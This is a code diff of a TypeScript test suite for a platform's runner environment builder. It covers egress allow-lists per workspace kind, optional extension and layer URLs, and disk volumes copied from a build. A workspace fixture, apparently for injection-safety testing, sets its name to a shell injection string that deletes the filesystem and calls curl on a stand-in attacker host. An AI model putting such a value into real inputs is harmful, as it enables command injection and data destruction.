@@ -24,6 +24,7 @@ import {
   type RunnerEnvContext,
 } from './env.ts'
 import { DockerRunnerProvider } from './providers/docker.ts'
+import { RESOURCE_CLASSES } from './provider.ts'
 import { FakeRunnerProvider } from './providers/fake.ts'
 import type { WorkspaceRow } from './store.ts'
 
@@ -64,6 +65,7 @@ function workspace(over: Partial<WorkspaceRow> = {}): WorkspaceRow {
     name: '"; rm -rf / # $(curl evil.example)',
     ownerUserId: '01970000-0000-7000-8000-0000000000bb',
     kind: 'interactive',
+    threadOf: null,
     specProjectId: null,
     nextWakeAt: null,
     resourceClass: 'small',
@@ -85,6 +87,8 @@ function workspace(over: Partial<WorkspaceRow> = {}): WorkspaceRow {
     createdAt: at,
     deletedAt: null,
     suspendedAt: null,
+    ownMachineId: null,
+    ownMachinePoolId: null,
     ...over,
   }
 }
@@ -98,9 +102,9 @@ function docker(config: PlatformConfig): DockerRunnerProvider {
   return new DockerRunnerProvider({ env: config.env === 'staging' ? 'development' : config.env, network: d.network, platformUrl: d.platformUrl, bootstrapDir: d.bootstrapDir, devGhCaFile: d.devGhCaFile, exec: async () => ({ code: 0, stdout: '', stderr: '' }) })
 }
 
-/** An `OrgTx` whose organisation is `rows` and whose ended instances are `ended`. */
-function fakeTx(rows: Array<{ slug: string; hosts: unknown }>, ended: string[] = []): OrgTx {
-  return { named: (name: string) => async () => (name === 'runners.instances_ended' ? ended.map((id) => ({ id })) : rows) } as unknown as OrgTx
+/** An `OrgTx` whose organisation is `rows`, whose ended instances are `ended` and whose workspace begins with the build `start`. */
+function fakeTx(rows: Array<{ slug: string; hosts: unknown }>, ended: string[] = [], start: Array<Record<string, string>> = []): OrgTx {
+  return { named: (name: string) => async () => (name === 'runners.instances_ended' ? ended.map((id) => ({ id })) : name === 'runners.disk_start' ? start : rows) } as unknown as OrgTx
 }
 
 describe('runnerEnv (PLT-07 step 5)', () => {
@@ -126,6 +130,9 @@ describe('runnerEnv (PLT-07 step 5)', () => {
     // #591: the instances known to have ended, only when there are some
     expect(env).not.toHaveProperty('NEXGILE_RUNNER_ENDED_IDS')
     expect(runnerEnv(config, new FakeRunnerProvider(), ctx({ endedInstanceIds: ['a', 'b'] })).NEXGILE_RUNNER_ENDED_IDS).toBe('a,b')
+    // MCH-3: whose disk this one began as, only when it did
+    expect(env).not.toHaveProperty('NEXGILE_RUNNER_VOLUME_FROM')
+    expect(runnerEnv(config, new FakeRunnerProvider(), ctx({ diskStart: { buildId: 'build', copyRef: 'copy', builderId: 'builder', sizeGiB: 10 } })).NEXGILE_RUNNER_VOLUME_FROM).toBe('build/builder')
     // Kept at the image's defaults (RUN-02 step 4), and no TLS or origin variables from this provider.
     for (const name of ['NEXGILE_RUNNER_ALLOWED_ORIGINS', 'NEXGILE_CONFIG_DIR', 'HOME', 'NEXGILE_WORKSPACE_ROOT', 'NEXGILE_RPC_TLS_CERT', 'NEXGILE_RUNNER_OTLP_ENDPOINT', 'NEXGILE_EGRESS_PRIVATE_ALLOW']) expect(env).not.toHaveProperty(name)
   })
@@ -147,6 +154,16 @@ describe('runnerEnv (PLT-07 step 5)', () => {
     const config = loadConfig({ ...BASE, RUNNER_OTLP_ENDPOINT: 'http://otel-collector:4318' })
     expect(runnerEnv(config, new FakeRunnerProvider(), ctx()).NEXGILE_RUNNER_OTLP_ENDPOINT).toBe('http://otel-collector:4318')
     expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx())).not.toHaveProperty('NEXGILE_RUNNER_OTLP_ENDPOINT')
+  })
+
+  test('NEXGILE_RUNNER_EXTENSION_STORE_URL only when RUNNER_EXTENSION_STORE_URL is set', () => {
+    expect(runnerEnv(loadConfig({ ...BASE, RUNNER_EXTENSION_STORE_URL: 'https://extensions.example.com' }), new FakeRunnerProvider(), ctx()).NEXGILE_RUNNER_EXTENSION_STORE_URL).toBe('https://extensions.example.com')
+    expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx())).not.toHaveProperty('NEXGILE_RUNNER_EXTENSION_STORE_URL')
+  })
+
+  test('NEXGILE_RUNNER_LAYERS_URL only when RUNNER_LAYERS_URL is set', () => {
+    expect(runnerEnv(loadConfig({ ...BASE, RUNNER_LAYERS_URL: 'https://mirror.example.com/layers' }), new FakeRunnerProvider(), ctx()).NEXGILE_RUNNER_LAYERS_URL).toBe('https://mirror.example.com/layers')
+    expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx())).not.toHaveProperty('NEXGILE_RUNNER_LAYERS_URL')
   })
 
   test('NEXGILE_EGRESS_PRIVATE_ALLOW: staging and the test organisations only; never in production or development', () => {
@@ -224,6 +241,24 @@ describe('the egress allow-list (RUN-09 step 3)', () => {
     expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx()).NEXGILE_EGRESS_ALLOWED_DOMAINS.split(',')).toEqual(egressAllowList(ctx()))
   })
 
+  test('SCN-2: the runner of a search reaches the hosts of its workspace and nothing else: no registry, no host of the organisation', () => {
+    const config = loadConfig(BASE)
+    const provider = new FakeRunnerProvider()
+    const hosts = { orgEgressHosts: ['npm.acme.example'], workspaceEgressHosts: ['github.com', 'api.deepseek.com'] }
+    removers.push(registerRunnerEgressHosts('interactive', () => ['kind.example.com']))
+    const search = runnerEnv(config, provider, ctx({ workspace: workspace({ kind: 'search_agent' }), ...hosts }))
+    expect([search.NEXGILE_EGRESS_ALLOWED_DOMAINS, search.NEXGILE_EGRESS_ONLY_LISTED]).toEqual(['github.com,api.deepseek.com', '1'])
+    // with nothing known it reaches nothing, and not everything
+    expect(runnerEnv(config, provider, ctx({ workspace: workspace({ kind: 'search_agent' }) }))).toMatchObject({ NEXGILE_EGRESS_ALLOWED_DOMAINS: '', NEXGILE_EGRESS_ONLY_LISTED: '1' })
+    for (const kind of ['interactive', 'review_agent', 'specs_agent', 'studio_agent'] as const) {
+      const env = runnerEnv(config, provider, ctx({ workspace: workspace({ kind }), ...hosts }))
+      expect(env.NEXGILE_EGRESS_ONLY_LISTED, kind).toBeUndefined()
+      expect(env.NEXGILE_EGRESS_ALLOWED_DOMAINS, kind).toContain('registry.npmjs.org')
+    }
+    // and nothing opens the reader of public pages for it
+    expect(Object.keys(search).filter((name) => /BROWSE_SECRET|WEB_SEARCH/.test(name))).toEqual([])
+  })
+
   test("RUN-19: a connection's host as the runner reaches it: loopback names become host.docker.internal in a Docker runner, nothing else changes", () => {
     const config = loadConfig(BASE)
     const docker = new DockerRunnerProvider({ env: 'development', network: 'n', platformUrl: 'http://host.docker.internal:8081', bootstrapDir: '/tmp/nexgile-env-test', devGhCaFile: '/tmp/no-such-ca.pem', exec: async () => ({ code: 0, stdout: '', stderr: '' }) })
@@ -284,7 +319,7 @@ describe('the egress allow-list (RUN-09 step 3)', () => {
     const logger = { warn: (msg: string, fields?: Record<string, unknown>) => lines.push({ msg, fields }) } as unknown as Logger
     const ws = workspace()
     const c = await runnerEnvContext(fakeTx([{ slug: 'acme', hosts: ['git.acme.example', 7, null, 'npm.acme.example'] }], ['inst-0']), ws, 'inst-1', logger)
-    expect(c).toEqual({ workspace: ws, orgSlug: 'acme', orgEgressHosts: ['git.acme.example', 'npm.acme.example'], workspaceEgressHosts: ['gitlab.acme.example', 'gitlab2.acme.example:8443'], runnerInstanceId: 'inst-1', endedInstanceIds: ['inst-0'] })
+    expect(c).toEqual({ workspace: ws, orgSlug: 'acme', orgEgressHosts: ['git.acme.example', 'npm.acme.example'], workspaceEgressHosts: ['gitlab.acme.example', 'gitlab2.acme.example:8443'], runnerInstanceId: 'inst-1', endedInstanceIds: ['inst-0'], diskStart: null })
     expect(asked).toEqual([`${ws.orgId}/${ws.id}`])
     expect(lines).toHaveLength(1)
     expect(lines[0]?.fields).toMatchObject({ event: 'runner_egress_source_failed', org_id: ws.orgId, workspace_id: ws.id })
@@ -292,5 +327,21 @@ describe('the egress allow-list (RUN-09 step 3)', () => {
     // No settings row (or no egress settings): no organisation hosts.
     expect((await runnerEnvContext(fakeTx([{ slug: 'acme', hosts: null }]), ws, 'inst-1')).orgEgressHosts).toEqual([])
     expect((await runnerEnvContext(fakeTx([]), ws, 'inst-1')).orgSlug).toBe('')
+  })
+
+  test('MCH-3: the volume of a workspace that begins with a build is made of its copy, once, and is not smaller', async () => {
+    const config = loadConfig(BASE)
+    const start = { buildId: 'b1', copyRef: 'nexgile-copy-0123456789abcdef0123', builderId: 'w1', resourceClass: 'large' }
+    const specOf = async (ws: WorkspaceRow, rows: Array<Record<string, string>>) => runnerSpec(config, new FakeRunnerProvider(), ws, { id: 'i1', image: 'x' }, await runnerEnvContext(fakeTx([], [], rows), ws, 'i1'))
+    const large = RESOURCE_CLASSES.large.diskGiB
+    const first = await specOf(workspace({ resourceClass: 'small', volumeRef: null }), [start])
+    expect(first.volume).toEqual({ name: 'data', mountPath: '/data', sizeGiB: large, from: { copyRef: start.copyRef } })
+    expect(first.env.NEXGILE_RUNNER_VOLUME_FROM).toBe('b1/w1')
+    const later = await specOf(workspace({ resourceClass: 'small', volumeRef: 'v1' }), [start])
+    expect(later.volume).toEqual({ name: 'data', mountPath: '/data', sizeGiB: large })
+    expect(later.env.NEXGILE_RUNNER_VOLUME_FROM).toBe('b1/w1')
+    expect((await specOf(workspace({ resourceClass: 'small', volumeRef: null }), [])).volume).toEqual({ name: 'data', mountPath: '/data', sizeGiB: RESOURCE_CLASSES.small.diskGiB })
+    // Never the workspace of an agent
+    expect((await specOf(workspace({ kind: 'specs_agent', volumeRef: null }), [start])).env).not.toHaveProperty('NEXGILE_RUNNER_VOLUME_FROM')
   })
 })
